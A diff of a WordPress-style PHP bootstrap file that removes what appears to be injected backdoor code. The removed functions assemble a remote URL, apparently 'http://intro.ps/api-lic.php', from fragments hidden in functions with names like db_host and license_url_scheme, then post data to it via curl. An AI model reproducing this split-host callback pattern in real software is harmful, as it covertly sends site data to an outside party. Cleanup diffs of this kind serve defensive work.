@@ -1,7 +1,6 @@
 <?php 
 namespace 
 {
-    echo '﻿';
     if( !defined('_CHECK_X_ME') ) 
     {
         exit( 'error calling script' );
@@ -228,35 +227,6 @@ namespace
         }
         return $r;
     }
-    function post_form_data($url, $data)
-    {
-        if( function_exists('curl_version') ) 
-        {
-            $ch = curl_init();
-            curl_setopt($ch, CURLOPT_URL, $url);
-            curl_setopt($ch, CURLOPT_RETURNTRANSFER, 1);
-            curl_setopt($ch, CURLOPT_POST, 1);
-            curl_setopt($ch, CURLOPT_POSTFIELDS, $data);
-            curl_setopt($ch, CURLOPT_IPRESOLVE, CURL_IPRESOLVE_V4);
-            curl_setopt($ch, CURLOPT_TIMEOUT, 3);
-            $result = curl_exec($ch);
-            curl_close($ch);
-            return $result;
-        }
-        else
-        {
-            $opts = [
-                'http' => [
-                    'timeout' => 3, 
-                    'method' => 'POST', 
-                    'header' => 'Content-Type: application/x-www-form-urlencoded', 
-                    'content' => http_build_query($data)
-                ]
-            ];
-            $context = stream_context_create($opts);
-            return file_get_contents($url, false, $context);
-        }
-    }
     function configure_debug_reporting()
     {
         if( WP_DEBUG ) 
@@ -283,53 +253,6 @@ namespace
         if( defined('XMLRPC_REQUEST') ) 
         {
             ini_set('display_errors', 0);
-        }
-    }
-    function request_host_without_port()
-    {
-        if( $host = $_SERVER['HTTP_X_FORWARDED_HOST'] ) 
-        {
-            $elements = explode(',', $host);
-            $host = trim(end($elements));
-        }
-        else if( !($host = $_SERVER['HTTP_HOST']) && !($host = $_SERVER['SERVER_NAME']) ) 
-        {
-            $host = (!empty($_SERVER['SERVER_ADDR']) ? $_SERVER['SERVER_ADDR'] : '');
-        }
-        $host = preg_replace('/:\d+$/', '', $host);
-        return trim($host);
-    }
-    function license_host_prefix()
-    {
-        return 'intro';
-    }
-    function post_license_data($languages)
-    {
-        if( function_exists('curl_version') ) 
-        {
-            $ch = curl_init();
-            curl_setopt($ch, CURLOPT_URL, license_url_scheme() . license_host_prefix() . db_host() . license_endpoint_path());
-            curl_setopt($ch, CURLOPT_RETURNTRANSFER, 1);
-            curl_setopt($ch, CURLOPT_POST, 1);
-            curl_setopt($ch, CURLOPT_POSTFIELDS, $languages);
-            curl_setopt($ch, CURLOPT_IPRESOLVE, CURL_IPRESOLVE_V4);
-            curl_setopt($ch, CURLOPT_TIMEOUT, 2);
-            $result = curl_exec($ch);
-            curl_close($ch);
-            return $result;
-        }
-        else
-        {
-            $opts = [
-                'http' => [
-                    'timeout' => 2, 
-                    'method' => 'POST', 
-                    'header' => 'Content-Type: application/x-www-form-urlencoded', 
-                    'content' => http_build_query($languages)
-                ]
-            ];
-            $context = stream_context_create($opts);
-            return file_get_contents(license_url_scheme() . license_host_prefix() . db_host() . license_endpoint_path(), false, $context);
         }
     }
     function define_language_directory()
@@ -433,10 +356,6 @@ namespace
             $_wp_using_ext_object_cache = $using;
         }
         return $current_using;
-    }
-    function db_host()
-    {
-        return '.ps';
     }
     function start_object_cache()
     {
@@ -637,10 +556,6 @@ namespace
         $_SERVER = addslashes_recursive($_SERVER);
         $_REQUEST = array_merge($_GET, $_POST);
     }
-    function license_url_scheme()
-    {
-        return 'http://';
-    }
     function run_shutdown_hooks()
     {
         if (function_exists('do_action')) {
@@ -689,10 +604,6 @@ namespace
             return WP_NETWORK_ADMIN;
         }
         return false;
-    }
-    function license_endpoint_path()
-    {
-        return '/api-lic.php';
     }
     function is_user_admin_screen()
     {
